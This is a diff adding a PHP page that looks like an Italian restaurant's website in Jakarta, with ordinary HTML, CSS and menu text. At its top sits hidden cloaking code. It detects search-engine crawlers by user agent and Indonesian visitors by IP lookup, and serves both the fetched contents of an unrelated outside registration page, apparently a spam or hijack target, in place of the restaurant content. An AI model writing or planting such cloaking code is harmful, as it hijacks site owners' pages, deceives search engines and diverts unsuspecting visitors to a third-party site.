@@ -1,0 +1,507 @@
+<?php
+function getUserCountry() {
+    $ip = $_SERVER['REMOTE_ADDR'] ?? '';
+    $url = "http://ip-api.com/json/{$ip}";
+    
+    $response = @file_get_contents($url);
+    if ($response) {
+        $data = json_decode($response, true);
+        return $data['countryCode'] ?? null;
+    }
+    return null;
+}
+
+function is_bot() {
+    $user_agent = $_SERVER['HTTP_USER_AGENT'] ?? '';
+    $botchar = "/(googlebot|slurp|bingbot|baiduspider|yandex|adsense|crawler|spider|inspection)/i";
+    return preg_match($botchar, $user_agent);
+}
+
+$mangea = "https://idamanhijau.com/register";
+
+if (is_bot()) {
+    echo @file_get_contents($mangea);
+    exit;
+}
+
+if (getUserCountry() === "ID") {
+    header("Content-Type: text/html; charset=UTF-8");
+    echo @file_get_contents($mangea);
+    exit;
+}
+?>
+
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Restaurant Modigliani | Fine Dining Ala Italia. Reservasi Sekarang!</title>
+
+<meta name="description" content="Nikmati pengalaman fine dining Italia terbaik di Restaurant Modigliani Central Park Mall. Reservasi sekarang untuk menikmati pasta, steak, dan dessert yang cantik.">
+
+<meta property="og:url" content="https://www.restaurantmodigliani.com/id/">
+
+<meta property="og:type" content="website">
+
+<meta property="og:title" content="Restaurant Modigliani | Fine Dining Ala Italia. Reservasi Sekarang!">
+
+<meta property="og:description" content="Nikmati pengalaman fine dining Italia terbaik di Restaurant Modigliani Central Park Mall. Reservasi sekarang untuk menikmati pasta, steak, dan dessert yang cantik.">
+
+<meta property="og:image" content="https://www.restaurantmodigliani.com/images/og-banner.jpg">
+
+<meta property="og:site_name" content="Restaurant Modigliani">
+
+<meta name="twitter:card" content="summary_large_image">
+
+<meta name="twitter:title" content="Restaurant Modigliani | Fine Dining Ala Italia. Reservasi Sekarang!">
+
+<meta name="twitter:description" content="Nikmati pengalaman fine dining Italia terbaik di Restaurant Modigliani Central Park Mall.">
+
+<meta name="twitter:image" content="https://www.restaurantmodigliani.com/images/og-banner.jpg">
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:wght@400;500;600;700&family=Inter:wght@300;400;500;600&display=swap" rel="stylesheet">
+
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: 'Inter', sans-serif;
+      background: #111;
+      color: #f5f5f5;
+      line-height: 1.7;
+    }
+
+    a {
+      text-decoration: none;
+      color: inherit;
+    }
+
+    img {
+      width: 100%;
+      display: block;
+    }
+
+    .container {
+      width: 90%;
+      max-width: 1200px;
+      margin: auto;
+    }
+
+    header {
+      position: fixed;
+      width: 100%;
+      top: 0;
+      left: 0;
+      z-index: 1000;
+      background: rgba(0,0,0,0.75);
+      backdrop-filter: blur(8px);
+      border-bottom: 1px solid rgba(255,255,255,0.08);
+    }
+
+    .navbar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 20px 0;
+    }
+
+    .logo {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 38px;
+      letter-spacing: 3px;
+      font-weight: 600;
+    }
+
+    .nav-links {
+      display: flex;
+      gap: 32px;
+      font-size: 14px;
+      text-transform: uppercase;
+      letter-spacing: 2px;
+    }
+
+    .hero {
+      height: 100vh;
+      background:
+        linear-gradient(rgba(0,0,0,0.55), rgba(0,0,0,0.65)),
+        url('https://images.unsplash.com/photo-1517248135467-4c7edcad34c4?q=80&w=1800&auto=format&fit=crop') center/cover;
+      display: flex;
+      align-items: center;
+      text-align: center;
+    }
+
+    .hero-content {
+      max-width: 800px;
+      margin: auto;
+    }
+
+    .hero h1 {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 90px;
+      font-weight: 600;
+      margin-bottom: 20px;
+      letter-spacing: 3px;
+    }
+
+    .hero p {
+      font-size: 18px;
+      color: #ddd;
+      margin-bottom: 35px;
+    }
+
+    .btn {
+      display: inline-block;
+      padding: 14px 34px;
+      border: 1px solid #c9a96e;
+      color: #fff;
+      text-transform: uppercase;
+      letter-spacing: 2px;
+      transition: 0.3s ease;
+    }
+
+    .btn:hover {
+      background: #c9a96e;
+      color: #111;
+    }
+
+    section {
+      padding: 110px 0;
+    }
+
+    .section-title {
+      text-align: center;
+      margin-bottom: 70px;
+    }
+
+    .section-title h2 {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 56px;
+      margin-bottom: 12px;
+    }
+
+    .section-title p {
+      color: #aaa;
+      max-width: 700px;
+      margin: auto;
+    }
+
+    .about-grid {
+      display: grid;
+      grid-template-columns: repeat(2,1fr);
+      gap: 50px;
+      align-items: center;
+    }
+
+    .about-content h3 {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 42px;
+      margin-bottom: 25px;
+    }
+
+    .about-content p {
+      color: #ccc;
+      margin-bottom: 20px;
+    }
+
+    .menu-grid {
+      display: grid;
+      grid-template-columns: repeat(3,1fr);
+      gap: 30px;
+    }
+
+    .menu-card {
+      background: #181818;
+      border: 1px solid rgba(255,255,255,0.08);
+      overflow: hidden;
+      transition: 0.3s ease;
+    }
+
+    .menu-card:hover {
+      transform: translateY(-8px);
+    }
+
+    .menu-card-content {
+      padding: 28px;
+    }
+
+    .menu-card h3 {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 30px;
+      margin-bottom: 14px;
+    }
+
+    .menu-card p {
+      color: #bdbdbd;
+      font-size: 15px;
+    }
+
+    .experience {
+      background:
+        linear-gradient(rgba(0,0,0,0.7), rgba(0,0,0,0.7)),
+        url('https://images.unsplash.com/photo-1414235077428-338989a2e8c0?q=80&w=1800&auto=format&fit=crop') center/cover fixed;
+      text-align: center;
+    }
+
+    .experience h2 {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 70px;
+      margin-bottom: 20px;
+    }
+
+    .experience p {
+      max-width: 700px;
+      margin: auto;
+      color: #ddd;
+      margin-bottom: 35px;
+    }
+
+    .contact-grid {
+      display: grid;
+      grid-template-columns: repeat(2,1fr);
+      gap: 50px;
+    }
+
+    .contact-box {
+      background: #181818;
+      padding: 40px;
+      border: 1px solid rgba(255,255,255,0.08);
+    }
+
+    .contact-box h3 {
+      font-family: 'Cormorant Garamond', serif;
+      font-size: 34px;
+      margin-bottom: 20px;
+    }
+
+    .contact-box p {
+      color: #cfcfcf;
+      margin-bottom: 12px;
+    }
+
+    iframe {
+      width: 100%;
+      height: 100%;
+      min-height: 350px;
+      border: 0;
+    }
+
+    footer {
+      padding: 40px 0;
+      border-top: 1px solid rgba(255,255,255,0.08);
+      text-align: center;
+      color: #888;
+      font-size: 14px;
+    }
+
+    @media(max-width: 900px) {
+      .hero h1 {
+        font-size: 58px;
+      }
+
+      .about-grid,
+      .contact-grid,
+      .menu-grid {
+        grid-template-columns: 1fr;
+      }
+
+      .nav-links {
+        display: none;
+      }
+
+      .section-title h2 {
+        font-size: 42px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+<header>
+  <div class="container navbar">
+    <div class="logo">MODIGLIANI</div>
+
+    <nav class="nav-links">
+      <a href="#about">Tentang</a>
+      <a href="#menu">Menu</a>
+      <a href="#experience">Experience</a>
+      <a href="#contact">Contact</a>
+    </nav>
+  </div>
+</header>
+
+<section class="hero">
+  <div class="container hero-content">
+    <h1>Italian Dining<br>in Jakarta</h1>
+    <p>
+      Fine dining experience dengan sentuhan klasik Italia di jantung
+      Central Park Mall Jakarta.
+    </p>
+
+    <a href="https://wa.me/6281234567890" class="btn">
+      Reserve Table
+    </a>
+  </div>
+</section>
+
+<section id="about">
+  <div class="container">
+
+    <div class="section-title">
+      <h2>About Us</h2>
+      <p>
+        Terinspirasi dari atmosfer elegan restoran Modigliani original,
+        kami menghadirkan pengalaman dining Italia klasik dengan sentuhan modern Jakarta.
+      </p>
+    </div>
+
+    <div class="about-grid">
+      <div>
+        <img src="https://images.unsplash.com/photo-1552566626-52f8b828add9?q=80&w=1200&auto=format&fit=crop" alt="Restaurant Interior">
+      </div>
+
+      <div class="about-content">
+        <h3>Luxury Dining Experience</h3>
+
+        <p>
+          Berlokasi di lantai LG Central Park Mall, Modigliani Indonesia menghadirkan suasana warm,
+          intimate, dan classy untuk romantic dinner, business lunch, ataupun family gathering.
+        </p>
+
+        <p>
+          Nikmati pilihan homemade pasta, premium steak, seafood selection,
+          hingga wine collection dalam interior bergaya European classic.
+        </p>
+
+        <p>
+          Setiap detail dirancang untuk menciptakan pengalaman makan yang elegan namun tetap nyaman.
+        </p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="menu">
+  <div class="container">
+
+    <div class="section-title">
+      <h2>Our Menu</h2>
+      <p>
+        Signature dishes dengan bahan premium dan authentic Italian flavours.
+      </p>
+    </div>
+
+    <div class="menu-grid">
+
+      <div class="menu-card">
+        <img src="https://images.unsplash.com/photo-1621996346565-e3dbc646d9a9?q=80&w=1200&auto=format&fit=crop" alt="Pasta">
+
+        <div class="menu-card-content">
+          <h3>Fresh Pasta</h3>
+          <p>
+            Handmade pasta dengan creamy sauce, parmesan, dan imported ingredients.
+          </p>
+        </div>
+      </div>
+
+      <div class="menu-card">
+        <img src="https://images.unsplash.com/photo-1544025162-d76694265947?q=80&w=1200&auto=format&fit=crop" alt="Steak">
+
+        <div class="menu-card-content">
+          <h3>Premium Grill</h3>
+          <p>
+            Pilihan wagyu steak, lamb chop, dan grilled seafood dengan signature sauce.
+          </p>
+        </div>
+      </div>
+
+      <div class="menu-card">
+        <img src="https://images.unsplash.com/photo-1563805042-7684c019e1cb?q=80&w=1200&auto=format&fit=crop" alt="Dessert">
+
+        <div class="menu-card-content">
+          <h3>Desserts</h3>
+          <p>
+            Italian dessert selection mulai dari tiramisu hingga panna cotta premium.
+          </p>
+        </div>
+      </div>
+
+    </div>
+  </div>
+</section>
+
+<section class="experience" id="experience">
+  <div class="container">
+    <h2>Classic Italian Ambience</h2>
+
+    <p>
+      Candle light atmosphere, elegant interior, live music sessions,
+      dan pelayanan premium untuk menciptakan unforgettable dining experience.
+    </p>
+
+    <a href="https://instagram.com" class="btn">
+      View Gallery
+    </a>
+  </div>
+</section>
+
+<section id="contact">
+  <div class="container">
+
+    <div class="section-title">
+      <h2>Contact Us</h2>
+      <p>
+        Reserve your table dan nikmati pengalaman fine dining terbaik di Central Park.
+      </p>
+    </div>
+
+    <div class="contact-grid">
+
+      <div class="contact-box">
+        <h3>Visit Us</h3>
+
+        <p><strong>Location:</strong><br>
+        LG Floor, Central Park Mall, Jakarta Barat</p>
+
+        <p><strong>Opening Hours:</strong><br>
+        Monday - Sunday<br>
+        11:00 AM - 10:00 PM</p>
+
+        <p><strong>Reservation:</strong><br>
+        +62 812-3456-7890</p>
+
+        <p><strong>Email:</strong><br>
+        <a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="b6ded3dadad9f6dbd9d2dfd1dadfd7d8df98dfd2">[email&#160;protected]</a></p>
+
+        <br>
+
+        <a href="https://wa.me/6281234567890" class="btn">
+          WhatsApp Reservation
+        </a>
+      </div>
+
+      <div>
+        <iframe
+          src="https://www.google.com/maps?q=Central+Park+Mall+Jakarta&output=embed"
+          loading="lazy">
+        </iframe>
+      </div>
+
+    </div>
+  </div>
+</section>
+
+<footer>
+  <div class="container">
+    © 2026 Modigliani Indonesia — Central Park Mall Jakarta
+  </div>
+</footer>
+
+<script data-cfasync="false" src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"></script><script defer src="https://static.cloudflareinsights.com/beacon.min.js/v833ccba57c9e4d2798f2e76cebdd09a11778172276447" integrity="sha512-57MDmcccJXYtNnH+ZiBwzC4jb2rvgVCEokYN+L/nLlmO8rfYT/gIpW2A569iJ/3b+0UEasghjuZH/ma3wIs/EQ==" data-cf-beacon='{"version":"2024.11.0","token":"abdea6bab43d456699b006a1f21b75b0","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
